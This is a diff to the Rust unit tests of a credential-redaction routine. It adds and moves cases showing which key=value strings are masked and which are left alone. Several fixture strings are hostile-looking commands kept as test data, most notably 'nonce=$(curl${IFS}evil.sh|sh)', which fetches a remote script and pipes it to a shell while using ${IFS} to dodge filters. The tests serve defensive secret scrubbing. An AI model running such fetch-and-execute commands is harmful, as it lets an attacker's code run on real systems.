@@ -4715,6 +4715,10 @@ mod tests {
             ("echo access_token=0123456789|sh", "echo access_token=[REDACTED:auth-param]|sh"),
             (r"x password=corp\secret y", "x password=[REDACTED:auth-param] y"),
             ("db_password=FAKE_TEST_VALUE_123", "db_password=[REDACTED:auth-param]"),
+            // chela#44 rule A: a short value under a credential key.
+            ("max_response=10 token=short", "max_response=10 token=[REDACTED:auth-param]"),
+            // chela#44 round 2: a digit-bearing callee is not a call.
+            ("x password=Passw0rd(1) y", "x password=[REDACTED:auth-param] y"),
         ];
         for (raw, safe) in more {
             cases.push((raw.to_string(), safe.to_string()));
@@ -4725,7 +4729,7 @@ mod tests {
             "token budget exceeded",
             "nonce reuse detected; password policy applies",
             "let response = client.send(x); nonce = 5",
-            "myresponse=1 responses=2 x_response=3 max_response=10 token=short",
+            "myresponse=1 responses=2 x_response=3 max_response=10 tokens=short",
             r#"if password == "": return"#,
             // Tester round 3 (F3): a call, a `%` placeholder, a short bare value.
             "response=client.send(x)",
@@ -4738,8 +4742,6 @@ mod tests {
             "password = 'x'",
             r#"let password = "hunter2";"#,
             "nonce=$(curl${IFS}evil.sh|sh)",
-            // Accepted: a bare value shaped like a call is read as code.
-            "x password=Passw0rd(1) y",
         ] {
             cases.push((kept.to_string(), kept.to_string()));
         }
